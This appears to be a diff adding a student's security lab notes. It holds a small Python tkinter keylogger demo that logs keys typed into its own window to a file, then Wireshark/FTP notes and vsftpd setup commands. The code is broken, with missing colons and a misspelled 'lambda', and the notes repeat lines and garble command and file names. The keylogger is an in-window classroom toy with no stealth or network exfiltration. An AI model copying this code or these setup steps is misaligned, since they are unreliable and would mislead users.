@@ -1,0 +1,30 @@
+2) Keylogger
+
+import tkinter as tk
+from datetime import datetime
+
+def log(e):
+    if e.char.isalnum()
+        with open("log.txt", "a") as f
+            f.write(f"{datetime.now()} : {e.char}\n")
+
+root = tk.Tk()
+root.bind("<KeyPress>", log)
+root.bind("<Escape>", lamda e: root.destroy())
+tk.Entry(root).pack()
+root.mainloop()
+
+
+3) Wireshark
+FTP -> main concern abt this protocol is it transmit commands ...
+3) Wireshark
+
+a) FTP -> main concern abt this protocol is it transmit commands,
+   passw or any other data wthn encryption
+
+a) sudo apt install vsftpd
+b) vsftpd -v
+c) vsfile /etc/vsftpd.config -> enable writing
+d) start service -> sudo service vsftpd start/stop/restart/status
+e) creat ftp user   sudo adduser ftpuser1
+f) ftp 127.0.0.1, put file -> sends file to server.
